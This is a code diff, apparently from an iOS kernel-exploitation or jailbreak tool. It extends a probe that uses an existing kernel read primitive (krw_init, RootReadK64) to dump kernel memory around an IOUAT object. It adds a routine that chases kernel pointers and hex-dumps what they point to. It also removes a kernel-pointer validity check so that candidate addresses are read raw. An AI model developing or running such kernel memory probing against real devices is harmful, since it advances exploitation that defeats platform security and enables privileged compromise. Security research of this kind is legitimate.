@@ -97,6 +97,15 @@ static void RootEmitHex(void (^emit)(NSString*), NSString* tag, uint64_t address
     }
 }
 
+static void RootPeekPointers(void (^emit)(NSString*), NSString* tag, uint64_t address, size_t qwords) {
+    for (size_t i = 0; i < qwords; ++i) {
+        uint64_t value = RootReadK64(address + i * 8);
+        if ((value >> 40) != 0xffffffULL) continue;   // 0xfffffff... kernel VA only
+        emit([NSString stringWithFormat:@"%@[%zu] ptr=%#llx", tag, i, value]);
+        RootEmitHex(emit, [NSString stringWithFormat:@"%@_%zu", tag, i], value, 0x40);
+    }
+}
+
 void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
     void (^finish)(BOOL) = [completion copy];
     void (^emit)(NSString*) = [^(NSString* line) {
@@ -104,7 +113,7 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
         if (log) log(line);
     } copy];
     dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
-      emit(@"start: IOUAT instance probe");
+      emit(@"start: IOUAT instance probe v2 (raw dump, no pointer gate)");
       int status = krw_init(^(NSString* line) { emit(line); });
       if (status != KRWStatusOK) {
           emit([NSString stringWithFormat:@"krw_init failed (%d): %@", status, krw_last_error()]);
@@ -124,11 +133,14 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
             base, mode, state, debug, s528, s530]);
       uint64_t candidate = s530 ? s530 : s528;
       emit([NSString stringWithFormat:@"candidate=%#llx", candidate]);
-      if (candidate && RCDemoKernelPointer(candidate)) {
+      // No pointer-validity gate: gLayoutReady is only initialised by the target
+      // resolver, so RCDemoKernelPointer() rejects everything here. Just try the
+      // read; krw_kreadbuf reports failure as an "unreadable" line.
+      if (candidate) {
           RootEmitHex(emit, @"cand", candidate, 0x100);
-      } else {
-          emit(@"candidate is not a kernel pointer");
+          RootPeekPointers(emit, @"hop", candidate, 16);
       }
+      RootEmitHex(emit, @"glob", base + 0x4e0, 0x90);
 
       id<MTLDevice> device = MTLCreateSystemDefaultDevice();
       emit([NSString stringWithFormat:@"metal device=%@", device ? device.name : @"(nil)"]);
@@ -148,9 +160,11 @@ void RootRun(void (^log)(NSString*), void (^completion)(BOOL)) {
       uint64_t s530b = RootReadK64(base + 0x530);
       emit([NSString stringWithFormat:@"after metal s528=%#llx s530=%#llx", s528b, s530b]);
       uint64_t candidate2 = s530b ? s530b : s528b;
-      if (candidate2 && RCDemoKernelPointer(candidate2)) {
+      if (candidate2) {
           RootEmitHex(emit, @"cand2", candidate2, 0x100);
+          RootPeekPointers(emit, @"hop2", candidate2, 16);
       }
+      RootEmitHex(emit, @"glob2", base + 0x4e0, 0x90);
       krw_deinit();
       finish(YES);
     });
